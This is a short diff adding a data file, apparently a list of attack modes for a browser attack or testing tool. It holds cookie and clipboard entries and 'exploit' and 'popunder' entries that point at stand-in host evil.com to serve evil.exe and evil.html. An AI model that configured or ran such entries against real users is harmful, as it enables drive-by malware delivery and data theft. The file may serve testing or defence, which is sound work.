@@ -1,0 +1,5 @@
+cookie
+clipboard
+exploit*http://evil.com/evil.exe*
+popunder*http://evil.com/evil.html*
+layer4*http://127.0.0.1:1234/*0*
